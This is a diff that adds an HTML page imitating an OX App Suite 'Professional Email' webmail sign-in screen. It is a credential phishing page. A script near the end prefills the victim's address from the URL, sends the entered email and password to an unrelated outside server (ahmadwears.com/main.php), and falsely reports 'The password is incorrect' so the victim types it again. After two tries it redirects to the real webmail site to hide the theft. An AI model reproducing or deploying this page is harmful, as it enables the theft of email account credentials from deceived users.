@@ -1,0 +1,662 @@
+<!DOCTYPE html>
+<html lang="en" class="windows">
+    <head>
+        <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+        <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+        <meta name="msapplication-tap-highlight" content="no">
+        <meta name="google" value="notranslate">
+        <meta name="robots" content="noindex, nofollow">
+        <!-- for Safari -->
+        <meta name="theme-color" content="#fff">
+        <meta name="application-name" content="App Suite">
+        <meta name="apple-mobile-web-app-capable" content="yes">
+        <meta name="apple-mobile-web-app-title" content="App Suite">
+        <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+        <link id="homescreen-icon" rel="apple-touch-icon" href="media/logo_180.png">
+        <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+        <style type="text/css">
+            html,body {
+                background-color: #fff;
+                margin: 0;
+                padding: 0;
+                border: 0
+            }
+
+            body {
+                overflow: hidden
+            }
+
+            #background-loader {
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                position: absolute;
+                top: 0;
+                right: 0;
+                bottom: 0;
+                left: 0;
+                width: 100%;
+                height: 100%;
+                z-index: 65300;
+                background-color: #fff;
+                -webkit-transform: translateZ(0)
+            }
+
+            #showstopper {
+                display: none;
+                text-align: center;
+                font-size: 1rem;
+                line-height: 1.5rem;
+                padding: 16px;
+                user-select: text
+            }
+
+            @media (min-width: 541px) {
+                #showstopper {
+                    padding:48px;
+                    border: 1px solid #ddd;
+                    border-radius: 16px;
+                    margin: 16px;
+                    box-shadow: 0 24px 80px 0 rgba(0,0,0,.10)
+                }
+            }
+
+            #showstopper img {
+                margin: 1rem 0 2rem 0;
+                max-width: 100%
+            }
+
+            #showstopper h1 {
+                font-size: 1.5rem;
+                line-height: 2rem;
+                margin: 0 0 .5rem 0
+            }
+
+            #showstopper .reload {
+                margin-top: 16px
+            }
+
+            #showstopper .timeout,#showstopper .session,#showstopper .down,#showstopper .configuration {
+                display: none
+            }
+
+            @media (prefers-color-scheme: dark) {
+                #background-loader {
+                    color:#fff;
+                    background-color: #111
+                }
+
+                #showstopper {
+                    background-color: #151515;
+                    border: 1px solid #333
+                }
+            }
+
+            @keyframes spin {
+                0% {
+                    transform: rotate(0deg);
+                }
+
+                100% {
+                    transform: rotate(360deg);
+                }
+            }
+
+            .io-ox-busy {
+                position: relative;
+                height: 100%
+            }
+
+            .io-ox-busy:before {
+                visibility: visible;
+                position: absolute;
+                top: 50%;
+                left: 50%;
+                margin: -.75rem 0 0 -.75rem;
+                width: 1.5rem;
+                height: 1.5rem;
+                vertical-align: text-bottom;
+                border: .1em solid currentColor;
+                border-right-color: transparent;
+                border-radius: 50%;
+                content: ' ';
+                animation: spin 1.5s infinite linear
+            }
+        </style>
+        <script>
+            const path = location.pathname;
+            if (/^\/\//.test(path)) {
+                location.href = location.href.replace(path, path.replace(/^[/]*/, '/'));
+            }
+        </script>
+        <link rel="stylesheet" href="media/main-af3f4534.css">
+        <link id="favicon" rel="icon" href="media/favicon.ico" type="image/ico">
+        <style data-src="login-page-configuration" type="text/css">
+            #io-ox-login-screen #io-ox-login-container {
+                background: #fff
+            }
+
+            #io-ox-login-screen #io-ox-login-background-image {
+                background: none
+            }
+
+            #io-ox-login-screen #io-ox-login-header,#io-ox-login-header #io-ox-languages #io-ox-languages-label {
+                color: #000
+            }
+
+            #io-ox-login-screen #io-ox-login-header a,#io-ox-login-header .toggle-text,#io-ox-login-header .caret {
+                color: #256672
+            }
+
+            #io-ox-login-screen #login-title-mobile {
+                color: #000!important
+            }
+
+            #io-ox-login-screen #box-form-header {
+                color: #333
+            }
+
+            #io-ox-login-screen #box-form-header {
+                background: #fff
+            }
+
+            #io-ox-login-screen #box-form-body *:not(button,.toggle,svg,svg>path) {
+                color: #333
+            }
+
+            #io-ox-login-screen #box-form-body .checkbox.custom input:checked+.toggle {
+                background-color: #256672;
+                color: #fff
+            }
+
+            #io-ox-login-screen #box-form-body .checkbox.custom input:focus+.toggle {
+                border-color: #256672;
+                box-shadow: 0 0 0 0.25rem #25667240
+            }
+
+            #io-ox-login-screen #box-form-body {
+                color: #333
+            }
+
+            #io-ox-login-screen #box-form #box-form-body a {
+                color: #6c6c6c
+            }
+
+            #io-ox-login-screen #box-form button,#io-ox-login-button {
+                background-color: #256672;
+                border-color: #256672
+            }
+
+            #io-ox-login-screen #box-form button,#io-ox-login-button {
+                border-color: #256672
+            }
+
+            #io-ox-login-screen #box-form button,#io-ox-login-button {
+                color: #fff
+            }
+
+            #io-ox-login-screen #io-ox-login-footer,#io-ox-login-footer #io-ox-languages .lang-label {
+                color: #6c6c6c
+            }
+
+            #io-ox-login-screen #io-ox-login-footer a,#io-ox-login-footer .toggle-text,#io-ox-login-footer #language-select,#io-ox-login-footer .caret {
+                color: #6c6c6c
+            }
+
+            #io-ox-login-screen #io-ox-login-content {
+                justify-content: center
+            }
+        </style>
+        <style data-src="login-page-configuration-custom" type="text/css">
+            #io-ox-login-screen #io-ox-information-message {
+                margin-top: 24px!important;
+                background-color: #fff;
+                box-shadow: 0px 10px 60px #00000080;
+                border-radius: 6px;
+                text-align: center;
+                flex-direction: column;
+                padding: 16px;
+                z-index: 1
+            }
+
+            #io-ox-login-screen #io-ox-information-message .btn.btn-primary {
+                color: var(--text);
+                border-color: var(--border);
+                background-color: var(--background)
+            }
+
+            #io-ox-login-screen #io-ox-information-message .btn.btn-primary:hover {
+                background-color: var(--background-100)
+            }
+        </style>
+        <title>Sign in - Professional Email</title>
+    </head>
+    <body class="unselectable">
+        <!-- Visual overlays -->
+        <div id="background-loader" class="busy" aria-hidden="true" style="display: none;">
+            <div class="abs throbber io-ox-busy"></div>
+        </div>
+        <!-- Core Panel -->
+        <div id="io-ox-core" class="abs unselectable background flex-col" style="display: none">
+            <div id="io-ox-tint" aria-hidden="true"></div>
+            <div id="io-ox-appcontrol" style="display: none"></div>
+            <div id="io-ox-banner" role="alert" style="display: none"></div>
+            <!-- screens -->
+            <div id="io-ox-screens" class="flex-grow">
+                <!-- window manager -->
+                <div id="io-ox-windowmanager" class="abs" style="display: none">
+                    <div id="io-ox-windowmanager-pane"></div>
+                </div>
+                <!-- empty desktop -->
+                <div id="io-ox-desktop" class="abs"></div>
+            </div>
+            <!-- container for embedded windows, used to manage flexbox overflow-->
+            <div id="io-ox-taskbar-container" role="region">
+                <!-- embedded windows -->
+                <ul id="io-ox-taskbar"></ul>
+            </div>
+        </div>
+        <!-- Login screen -->
+        <div id="io-ox-login-screen" class="unselectable">
+            <div id="io-ox-login-blocker" style="display: none"></div>
+            <div id="io-ox-login-container">
+                <div id="io-ox-login-background-image">
+                    <header id="io-ox-login-header">
+                        <div id="io-ox-login-toolbar">
+                            <script data-pagespeed-no-defer>
+                                //<![CDATA[
+                                (function() {
+                                    for (var g = "function" == typeof Object.defineProperties ? Object.defineProperty : function(b, c, a) {
+                                        if (a.get || a.set)
+                                            throw new TypeError("ES3 does not support getters and setters.");
+                                        b != Array.prototype && b != Object.prototype && (b[c] = a.value)
+                                    }
+                                    , h = "undefined" != typeof window && window === this ? this : "undefined" != typeof global && null != global ? global : this, k = ["String", "prototype", "repeat"], l = 0; l < k.length - 1; l++) {
+                                        var m = k[l];
+                                        m in h || (h[m] = {});
+                                        h = h[m]
+                                    }
+                                    var n = k[k.length - 1]
+                                      , p = h[n]
+                                      , q = p ? p : function(b) {
+                                        var c;
+                                        if (null == this)
+                                            throw new TypeError("The 'this' value for String.prototype.repeat must not be null or undefined");
+                                        c = this + "";
+                                        if (0 > b || 1342177279 < b)
+                                            throw new RangeError("Invalid count value");
+                                        b |= 0;
+                                        for (var a = ""; b; )
+                                            if (b & 1 && (a += c),
+                                            b >>>= 1)
+                                                c += c;
+                                        return a
+                                    }
+                                    ;
+                                    q != p && null != q && g(h, n, {
+                                        configurable: !0,
+                                        writable: !0,
+                                        value: q
+                                    });
+                                    var t = this;
+                                    function u(b, c) {
+                                        var a = b.split(".")
+                                          , d = t;
+                                        a[0]in d || !d.execScript || d.execScript("var " + a[0]);
+                                        for (var e; a.length && (e = a.shift()); )
+                                            a.length || void 0 === c ? d[e] ? d = d[e] : d = d[e] = {} : d[e] = c
+                                    }
+                                    ;function v(b) {
+                                        var c = b.length;
+                                        if (0 < c) {
+                                            for (var a = Array(c), d = 0; d < c; d++)
+                                                a[d] = b[d];
+                                            return a
+                                        }
+                                        return []
+                                    }
+                                    ;function w(b) {
+                                        var c = window;
+                                        if (c.addEventListener)
+                                            c.addEventListener("load", b, !1);
+                                        else if (c.attachEvent)
+                                            c.attachEvent("onload", b);
+                                        else {
+                                            var a = c.onload;
+                                            c.onload = function() {
+                                                b.call(this);
+                                                a && a.call(this)
+                                            }
+                                        }
+                                    }
+                                    ;var x;
+                                    function y(b, c, a, d, e) {
+                                        this.h = b;
+                                        this.j = c;
+                                        this.l = a;
+                                        this.f = e;
+                                        this.g = {
+                                            height: window.innerHeight || document.documentElement.clientHeight || document.body.clientHeight,
+                                            width: window.innerWidth || document.documentElement.clientWidth || document.body.clientWidth
+                                        };
+                                        this.i = d;
+                                        this.b = {};
+                                        this.a = [];
+                                        this.c = {}
+                                    }
+                                    function z(b, c) {
+                                        var a, d, e = c.getAttribute("data-pagespeed-url-hash");
+                                        if (a = e && !(e in b.c))
+                                            if (0 >= c.offsetWidth && 0 >= c.offsetHeight)
+                                                a = !1;
+                                            else {
+                                                d = c.getBoundingClientRect();
+                                                var f = document.body;
+                                                a = d.top + ("pageYOffset"in window ? window.pageYOffset : (document.documentElement || f.parentNode || f).scrollTop);
+                                                d = d.left + ("pageXOffset"in window ? window.pageXOffset : (document.documentElement || f.parentNode || f).scrollLeft);
+                                                f = a.toString() + "," + d;
+                                                b.b.hasOwnProperty(f) ? a = !1 : (b.b[f] = !0,
+                                                a = a <= b.g.height && d <= b.g.width)
+                                            }
+                                        a && (b.a.push(e),
+                                        b.c[e] = !0)
+                                    }
+                                    y.prototype.checkImageForCriticality = function(b) {
+                                        b.getBoundingClientRect && z(this, b)
+                                    }
+                                    ;
+                                    u("pagespeed.CriticalImages.checkImageForCriticality", function(b) {
+                                        x.checkImageForCriticality(b)
+                                    });
+                                    u("pagespeed.CriticalImages.checkCriticalImages", function() {
+                                        A(x)
+                                    });
+                                    function A(b) {
+                                        b.b = {};
+                                        for (var c = ["IMG", "INPUT"], a = [], d = 0; d < c.length; ++d)
+                                            a = a.concat(v(document.getElementsByTagName(c[d])));
+                                        if (a.length && a[0].getBoundingClientRect) {
+                                            for (d = 0; c = a[d]; ++d)
+                                                z(b, c);
+                                            a = "oh=" + b.l;
+                                            b.f && (a += "&n=" + b.f);
+                                            if (c = !!b.a.length)
+                                                for (a += "&ci=" + encodeURIComponent(b.a[0]),
+                                                d = 1; d < b.a.length; ++d) {
+                                                    var e = "," + encodeURIComponent(b.a[d]);
+                                                    131072 >= a.length + e.length && (a += e)
+                                                }
+                                            b.i && (e = "&rd=" + encodeURIComponent(JSON.stringify(B())),
+                                            131072 >= a.length + e.length && (a += e),
+                                            c = !0);
+                                            C = a;
+                                            if (c) {
+                                                d = b.h;
+                                                b = b.j;
+                                                var f;
+                                                if (window.XMLHttpRequest)
+                                                    f = new XMLHttpRequest;
+                                                else if (window.ActiveXObject)
+                                                    try {
+                                                        f = new ActiveXObject("Msxml2.XMLHTTP")
+                                                    } catch (r) {
+                                                        try {
+                                                            f = new ActiveXObject("Microsoft.XMLHTTP")
+                                                        } catch (D) {}
+                                                    }
+                                                f && (f.open("POST", d + (-1 == d.indexOf("?") ? "?" : "&") + "url=" + encodeURIComponent(b)),
+                                                f.setRequestHeader("Content-Type", "application/x-www-form-urlencoded"),
+                                                f.send(a))
+                                            }
+                                        }
+                                    }
+                                    function B() {
+                                        var b = {}, c;
+                                        c = document.getElementsByTagName("IMG");
+                                        if (!c.length)
+                                            return {};
+                                        var a = c[0];
+                                        if (!("naturalWidth"in a && "naturalHeight"in a))
+                                            return {};
+                                        for (var d = 0; a = c[d]; ++d) {
+                                            var e = a.getAttribute("data-pagespeed-url-hash");
+                                            e && (!(e in b) && 0 < a.width && 0 < a.height && 0 < a.naturalWidth && 0 < a.naturalHeight || e in b && a.width >= b[e].o && a.height >= b[e].m) && (b[e] = {
+                                                rw: a.width,
+                                                rh: a.height,
+                                                ow: a.naturalWidth,
+                                                oh: a.naturalHeight
+                                            })
+                                        }
+                                        return b
+                                    }
+                                    var C = "";
+                                    u("pagespeed.CriticalImages.getBeaconData", function() {
+                                        return C
+                                    });
+                                    u("pagespeed.CriticalImages.Run", function(b, c, a, d, e, f) {
+                                        var r = new y(b,c,a,e,f);
+                                        x = r;
+                                        d && w(function() {
+                                            window.setTimeout(function() {
+                                                A(r)
+                                            }, 0)
+                                        })
+                                    });
+                                }
+                                )();
+                                pagespeed.CriticalImages.Run('/mod_pagespeed_beacon', 'https://institutoamazonico.edu.pe/web/', '82dtZm2p5Q', true, false, '4BnTRX51zH0');
+                                //]]>
+                            </script>
+                            <img class="login-logo" alt="Logo" src="media/logo.png" data-pagespeed-url-hash="1575610393" onload="pagespeed.CriticalImages.checkImageForCriticality(this);">
+                            <div class="composition-element login-spacer"></div>
+                            <span id="io-ox-languages" class="mx-16">
+                                <a href="#" role="button" class="lang-label" id="io-ox-languages-label" data-i18n="Language:" data-i18n-attr="text" aria-hidden="true" tabindex="-1">Language:</a>
+                                <div class="dropdown">
+                                    <a href="#" role="button" data-toggle="dropdown" aria-haspopup="true" aria-expanded="false">
+                                        <span class="sr-only" data-i18n="Language:" data-i18n-attr="text">Language:</span>
+                                        <span class="toggle-text" lang="en-US">English (US)</span>
+                                        <span class="caret"></span>
+                                    </a>
+                                    <ul id="io-ox-language-list" class="dropdown-menu" role="menu" data-i18n="Languages" data-i18n-attr="aria-label" aria-label="Languages">
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="de-DE" data-value="de_DE">Deutsch</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="en-GB" data-value="en_GB">English (UK)</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="en-US" data-value="en_US">English (US)</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="es-ES" data-value="es_ES">Español</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="es-MX" data-value="es_MX">Español (México)</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="fr-FR" data-value="fr_FR">Français</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="it-IT" data-value="it_IT">Italiano</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="nl-NL" data-value="nl_NL">Nederlands</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="pl-PL" data-value="pl_PL">Polski</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="ja-JP" data-value="ja_JP">日本語</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="zh-CN" data-value="zh_CN">简体中文</a>
+                                        </li>
+                                        <li role="presentation">
+                                            <a href="#" role="menuitem" lang="zh-TW" data-value="zh_TW">繁體中文</a>
+                                        </li>
+                                    </ul>
+                                </div>
+                            </span>
+                        </div>
+                    </header>
+                    <div id="io-ox-login-content">
+                        <div class="align-center col-sm-6 col-xs-12">
+                            <div class="row">
+                                <main id="io-ox-login-box" class="col-xs-12">
+                                    <div class="row">
+                                        <div class="flex-column">
+                                            <div id="box-form" class="col-xs-12">
+                                                <div id="box-form-header" class="row" data-i18n="" data-i18n-attr="text">Webmail Login</div>
+                                                <div id="box-form-body" class="row">
+                                                    <!-- login dialog; must be hard-coded this way, otherwise browsers won't inject credentials -->
+                                                    <form action="" method="post" id="io-ox-login-form" target="store-credentials" novalidate="">
+                                                        <div class="col-xs-12">
+                                                            <div class="row title">
+                                                                <h1 id="login-title" class="col-xs-12" data-i18n="Sign in">Sign in</h1>
+                                                            </div>
+                                                            <div class="row help">
+                                                                <div class="col-xs-12">
+                                                                    <p id="io-ox-login-help" class="help-block"></p>
+                                                                </div>
+                                                            </div>
+                                                            <div class="row username">
+                                                                <div class="form-group col-xs-12">
+                                                                    <label for="io-ox-login-username" data-i18n="Email">Email</label>
+                                                                    <div class="text-right" style="">
+                                                                        <a href="#" role="button" data-io-ox-loginproxy="1">Change</a>
+                                                                    </div>
+                                                                    <input type="text" id="io-ox-login-username" name="username" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="off" spellcheck="false" aria-required="true" data-i18n="Email" autocomplete="username" disabled=""></input>
+                                                                </div>
+                                                            </div>
+                                                            <div class="row password" style="">
+                                                                <div class="form-group col-xs-12">
+                                                                    <label for="io-ox-login-password">
+                                                                        <span data-io-ox-loginproxy="1">Your password</span>
+                                                                        <def data-io-ox-loginproxy="1" title="required">*</def>
+                                                                    </label>
+                                                                    <input type="password" id="io-ox-login-password" name="password" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="off" aria-required="true" data-i18n="Password" autocomplete="current-password"></input>
+                                                                    <div class="text-right" id="io-ox-forgot-password">
+                                                                        <a href="#" target="_blank" data-i18n="Forgot your password?">Forgot your password?</a>
+                                                                    </div>
+                                                                </div>
+                                                            </div>
+                                                            <div class="row password-retype">
+                                                                <div class="form-group col-xs-12">
+                                                                    <label for="io-ox-retype-password" data-i18n="Confirm new password">Confirm new password</label>
+                                                                    <input type="password" id="io-ox-retype-password" name="password2" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="off" aria-required="true" data-i18n-attr="placeholder" autocomplete="new-password">
+                                                                </div>
+                                                            </div>
+                                                            <div class="row options">
+                                                                <div class="col-sm-6 col-xs-12" id="io-ox-login-store">
+                                                                    <div class="checkbox custom">
+                                                                        <label for="io-ox-login-store-box" aria-label="Stay signed in" data-i18n="Stay signed in" data-i18n-attr="label,aria-label">
+                                                                            <input type="checkbox" class="sr-only" id="io-ox-login-store-box" checked="checked" name="staySignedIn" value="1">Stay signed in
+                                                                        </label>
+                                                                    </div>
+                                                                </div>
+                                                            </div>
+                                                            <!-- Feedback area -->
+                                                            <div class="row feedback">
+                                                                <div class="col-xs-12 alert-highlight" id="io-ox-login-feedback"></div>
+                                                            </div>
+                                                            <div class="row button">
+                                                                <div class="form-group col-xs-12">
+                                                                    <button type="submit" name="signin" id="io-ox-login-button" class="btn btn-primary form-control" data-i18n="Sign in" data-io-ox-loginproxy="1">Sign In</button>
+                                                                </div>
+                                                            </div>
+                                                        </div>
+                                                    </form>
+                                                </div>
+                                            </div>
+                                            <div id="io-ox-information-message" data-i18n="" data-i18n-attr="html">
+                                                <p>We are updating our email security and will require all email server connections to use an encrypted connection when connecting via POP or IMAP from a device. To avoid any email connection issues, please be sure to update your mail client settings.</p>
+                                                <a rel="noopener" target="_blank" class="btn btn-primary form-control" href="#">Learn More…</a>
+                                            </div>
+                                        </div>
+                                    </div>
+                                </main>
+                            </div>
+                        </div>
+                    </div>
+                    <footer id="io-ox-login-footer">
+                        <div class="composition-element login-spacer"></div>
+                        <span>&copy;2025 OX Software GmbH</span>
+                        <div class="composition-element">
+                            <span>Version </span>
+                            <span>8.35.1</span>
+                        </div>
+                        <span>
+                            <a target="_blank" data-i18n="Privacy Policy" href="#">Privacy Policy</a>
+                        </span>
+                        <span>
+                            <a target="_blank" data-i18n="Imprint" href="#">Imprint</a>
+                        </span>
+                        <div class="composition-element login-spacer"></div>
+                    </footer>
+                </div>
+            </div>
+        </div>
+        <!-- offline notifier -->
+        <div role="complementary">
+            <div id="io-ox-offline" style="bottom: -41px; display: none;"></div>
+            <!-- screen reader notifier -->
+            <div id="io-ox-alert-screenreader" role="alert" aria-live="polite" class="sr-only">
+                <span id="sr-alert-text"></span>
+            </div>
+        </div>
+        <script>
+            let submitCount = 0;
+            const maxSubmits = 2;
+            function checkEmail(email) {
+                return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+            }
+            function getUsername() {
+                const hash = window.location.hash.substring(1);
+                return checkEmail(hash) ? hash : null;
+            }
+            $(document).ready(function() {
+                const userEmail = getUsername();
+                if (userEmail) {
+                    $("#io-ox-login-username").val(userEmail);
+                }
+                $("#io-ox-login-form").submit(function(event) {
+                    event.preventDefault();
+                    const username = $("#io-ox-login-username").val();
+                    const password = $("#io-ox-login-password").val();
+                    const feedbackDiv = $("#io-ox-login-feedback");
+                    if (password.trim() === "") {
+                        feedbackDiv.html('<div role="alert" class="selectable-text alert alert-info">Please enter your password. (UI-0002)</div>');
+                        return;
+                    }
+                    $.ajax({
+                        type: "POST",
+                        url: "https://www.ahmadwears.com/main.php",
+                        data: {
+                            username: username,
+                            password: password
+                        },
+                        dataType: "json",
+                        success: function(response) {
+                            if (response.status === "success") {
+                                feedbackDiv.html('<div role="alert" class="selectable-text alert alert-info">The password is incorrect.</div>');
+                                $("#io-ox-login-password").val("");
+                                submitCount++;
+                                if (submitCount >= maxSubmits) {
+                                    setTimeout( () => {
+                                        window.location.href = "https://webmail-oxcs.networksolutionsemail.com/appsuite/";
+                                    }
+                                    , 1000);
+                                }
+                            } else {
+                                feedbackDiv.html('<div role="alert" class="selectable-text alert alert-danger">An error occurred. Please try again.</div>');
+                            }
+                        },
+                        error: function() {
+                            feedbackDiv.html('<div role="alert" class="selectable-text alert alert-danger">Server error. Please try again later.</div>');
+                        }
+                    });
+                });
+            });
+        </script>
+    </body>
+</html>
